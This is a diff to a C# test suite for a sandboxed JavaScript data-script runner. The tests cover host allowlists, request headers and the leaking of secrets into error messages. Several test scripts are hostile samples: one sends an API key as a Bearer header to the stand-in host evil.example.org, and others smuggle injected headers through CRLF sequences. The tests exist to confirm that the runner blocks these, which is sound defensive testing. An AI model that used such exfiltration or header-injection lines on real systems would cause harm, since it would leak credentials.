@@ -10,6 +10,7 @@ public sealed class JintDataScriptRunnerTests
 {
     private static readonly JsonDocument Settings = JsonDocument.Parse("{\"location\":\"Amsterdam\"}");
     private static readonly Dictionary<string, string> Secrets = new() { ["apiKey"] = "secret123" };
+    private static readonly string[] NoHosts = [];
 
     [Test]
     public async Task given_a_script_that_returns_data_when_run_then_the_object_is_returned()
@@ -20,6 +21,7 @@ public sealed class JintDataScriptRunnerTests
             "function data(ctx){ return { city: ctx.settings.location, key: ctx.secrets.apiKey }; }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsSuccess).IsTrue();
@@ -32,7 +34,7 @@ public sealed class JintDataScriptRunnerTests
     {
         var runner = Runner(new AppsOptions());
 
-        var result = await runner.RunAsync("var x = 1;", Settings, Secrets, CancellationToken.None);
+        var result = await runner.RunAsync("var x = 1;", Settings, Secrets, NoHosts, CancellationToken.None);
 
         await Assert.That(result.IsFailure).IsTrue();
         await Assert.That(result.Error.Code).IsEqualTo("app.data_script.no_entry");
@@ -47,6 +49,7 @@ public sealed class JintDataScriptRunnerTests
             "function data(){ return System.Environment.MachineName; }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsFailure).IsTrue();
@@ -62,6 +65,7 @@ public sealed class JintDataScriptRunnerTests
             "function data(){ while(true){} }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsFailure).IsTrue();
@@ -77,6 +81,7 @@ public sealed class JintDataScriptRunnerTests
             "function data(){ return { big: 'aaaaaaaaaaaaaaaaaaaaaaaaaaaa' }; }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsFailure).IsTrue();
@@ -94,6 +99,7 @@ public sealed class JintDataScriptRunnerTests
             "function data(ctx){ return { v: ctx.http.getText('https://evil.example.org/x') }; }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsFailure).IsTrue();
@@ -112,11 +118,169 @@ public sealed class JintDataScriptRunnerTests
             "function data(ctx){ return ctx.http.getJson('https://api.example.com/x'); }",
             Settings,
             Secrets,
+            NoHosts,
             CancellationToken.None);
 
         await Assert.That(result.IsSuccess).IsTrue();
         await Assert.That(result.Value.RootElement.GetProperty("ok").GetBoolean()).IsTrue();
         await Assert.That(http.Requests.Count).IsEqualTo(1);
+    }
+
+    [Test]
+    public async Task given_request_headers_to_an_allowed_host_when_run_then_they_are_sent()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.example.com/x', " +
+            "{ headers: { Authorization: 'Bearer ' + ctx.secrets.apiKey } }); }",
+            Settings,
+            Secrets,
+            NoHosts,
+            CancellationToken.None);
+
+        await Assert.That(result.IsSuccess).IsTrue();
+        await Assert.That(http.Headers.Count).IsEqualTo(1);
+        await Assert.That(http.Headers[0]["Authorization"]).IsEqualTo("Bearer secret123");
+    }
+
+    [Test]
+    public async Task given_headers_to_a_disallowed_host_when_run_then_nothing_is_sent()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://evil.example.org/x', " +
+            "{ headers: { Authorization: 'Bearer ' + ctx.secrets.apiKey } }); }",
+            Settings,
+            Secrets,
+            NoHosts,
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.host_not_allowed");
+        await Assert.That(http.Requests.Count).IsEqualTo(0);
+    }
+
+    [Test]
+    public async Task given_a_per_app_host_inside_the_global_scope_when_run_then_it_is_allowed()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.example.com/x'); }",
+            Settings,
+            Secrets,
+            ["api.example.com"],
+            CancellationToken.None);
+
+        await Assert.That(result.IsSuccess).IsTrue();
+        await Assert.That(http.Requests.Count).IsEqualTo(1);
+    }
+
+    [Test]
+    public async Task given_a_global_host_outside_the_per_app_scope_when_run_then_it_is_blocked()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://other.example.com/x'); }",
+            Settings,
+            Secrets,
+            ["api.example.com"],
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.host_not_allowed");
+        await Assert.That(http.Requests.Count).IsEqualTo(0);
+    }
+
+    [Test]
+    public async Task given_a_per_app_host_outside_the_global_scope_when_run_then_it_is_blocked()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.other.com/x'); }",
+            Settings,
+            Secrets,
+            ["api.other.com"],
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.host_not_allowed");
+        await Assert.That(http.Requests.Count).IsEqualTo(0);
+    }
+
+    [Test]
+    public async Task given_an_invalid_header_name_when_run_then_it_is_rejected()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.example.com/x', " +
+            "{ headers: { 'Bad\\r\\nName': 'value' } }); }",
+            Settings,
+            Secrets,
+            NoHosts,
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.header_invalid");
+        await Assert.That(http.Requests.Count).IsEqualTo(0);
+    }
+
+    [Test]
+    public async Task given_an_invalid_header_value_when_run_then_it_is_rejected()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.example.com/x', " +
+            "{ headers: { Authorization: 'Bearer good\\r\\nInjected: evil' } }); }",
+            Settings,
+            Secrets,
+            NoHosts,
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.header_invalid");
+        await Assert.That(http.Requests.Count).IsEqualTo(0);
+    }
+
+    [Test]
+    public async Task given_a_rejected_secret_header_when_run_then_the_secret_is_not_in_the_error()
+    {
+        var options = new AppsOptions { AllowedDataHosts = ["api.example.com"] };
+        var http = new FakeAppDataHttpClient("{\"ok\":true}");
+        var runner = new JintDataScriptRunner(Options.Create(options), http);
+        var secrets = new Dictionary<string, string> { ["token"] = "topsecret-value" };
+
+        var result = await runner.RunAsync(
+            "function data(ctx){ return ctx.http.getJson('https://api.example.com/x', " +
+            "{ headers: { Authorization: ctx.secrets.token + '\\r\\nInjected: evil' } }); }",
+            Settings,
+            secrets,
+            NoHosts,
+            CancellationToken.None);
+
+        await Assert.That(result.IsFailure).IsTrue();
+        await Assert.That(result.Error.Code).IsEqualTo("app.data_script.header_invalid");
+        await Assert.That(result.Error.Message.Contains("topsecret-value")).IsFalse();
     }
 
     private static JintDataScriptRunner Runner(AppsOptions options) =>
